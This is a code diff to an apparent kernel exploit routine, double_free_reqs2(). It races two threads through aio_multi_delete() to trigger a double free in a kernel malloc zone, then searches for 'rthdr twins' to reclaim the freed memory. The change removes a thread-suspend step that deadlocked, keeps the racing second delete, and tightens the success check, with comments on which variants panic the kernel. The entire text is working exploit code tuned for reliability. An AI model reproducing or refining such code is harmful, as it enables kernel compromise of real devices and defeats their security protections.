@@ -837,73 +837,29 @@ async function double_free_reqs2() {
       throw new SyscallError('Unable to yield scheduler !!');
     }
 
-    // both threads share core 7. after the yield the worker either sleeps
-    // inside soclose() or has already completed. catch it in the former case.
-    let suspend_ret = -1;
-
-    if (wtid > 0 && fn.thr_suspend_ucontext !== undefined && fn.thr_resume_ucontext !== undefined) {
-      suspend_ret = fn.thr_suspend_ucontext.invoke(wtid);
-    }
-
-    const suspended = suspend_ret === 0;
-
-    if (verbose) {
-      logger.debug(`suspend worker ${wtid}: ${suspend_ret}`);
-    }
-
+    // Both threads share core 7. Let the worker enter aio_multi_delete() and
+    // park inside soclose() on the filled send queue. Do not suspend it here:
+    // aio_multi_delete() still owns the batch lock while the socket close runs,
+    // so a suspended worker deadlocks the second delete on that lock.
     let won_race_this = false;
 
-    // Only a successfully suspended worker can be raced. If suspend failed
-    // the worker has already finished its delete, so polling would only
-    // return ESRCH and the extra delete would be unsafe.
-    if (suspended) {
-      try {
-        // Never call aio_multi_poll() here. On 14.04 the request entry slot is
-        // already NULLed once the worker is inside aio_multi_delete(), so
-        // polling the id NULL-derefs the kernel and panics (every run did).
-        // The worker writes race_out[1] only after its delete returns, so when
-        // it is still 0xffffffff the worker is parked inside soclose() with
-        // the request unlinked but its slot still live: exactly the window the
-        // second delete needs.
-        const worker_inside = race_out[1] === 0xffffffff;
-        logger.debug(`worker inside delete: ${worker_inside}`);
+    const worker_inside = race_out[1] === 0xffffffff;
+    logger.debug(`worker inside delete: ${worker_inside}`);
 
-        if (worker_inside) {
-          // PANIC: double free on the 0x80 malloc zone. important kernel
-          // data may alias
-          if (verbose) {
-            logger.debug('main delete: enter');
-          }
-
-          fn.aio_multi_delete.invoke(which_id_addr, 1, race_out_addr);
-
-          if (verbose) {
-            logger.debug('main delete: returned');
-          }
-
-          won_race_this = true;
-        }
-      } finally {
-        if (wtid > 0 && fn.thr_resume_ucontext !== undefined) {
-          if (verbose) {
-            logger.debug('resume: enter');
-          }
-
-          const resume_ret = fn.thr_resume_ucontext.invoke(wtid);
-
-          if (verbose) {
-            logger.debug(`resume worker ${wtid}: ${resume_ret}`);
-          }
-        }
-      }
-    } else {
+    if (worker_inside) {
+      // PANIC: double free on the 0x80 malloc zone. important kernel data may
+      // alias
       if (verbose) {
-        logger.debug('suspend failed; worker already finished its delete');
+        logger.debug('main delete: enter');
       }
 
-      if (wtid > 0 && fn.thr_resume_ucontext !== undefined) {
-        fn.thr_resume_ucontext.invoke(wtid);
+      fn.aio_multi_delete.invoke(which_id_addr, 1, race_out_addr);
+
+      if (verbose) {
+        logger.debug('main delete: returned');
       }
+
+      won_race_this = true;
     }
 
     await race_task;
@@ -915,10 +871,11 @@ async function double_free_reqs2() {
     if (won_race_this) {
       let verify_won_race = false;
 
-      // upstream only requires the two delete results to match: both threads
-      // operated on the same request state, so the double free did occur.
-      if (race_out[0] === race_out[1]) {
-        logger.info(`race delete results match: 0x${(race_out[0] >>> 0).toString(16)}`);
+      // Upstream requires both deletes to report success: the worker freed
+      // the request and the main thread freed the same slot again while it
+      // was still live, so a matching non-zero error is not a win.
+      if (race_out[0] === 0 && race_out[1] === 0) {
+        logger.info(`race delete results: main 0x0, worker 0x0`);
         logger.info('Looking for rthdr twins...');
 
         // RESTORE: double freed memory has been reclaimed with harmless data
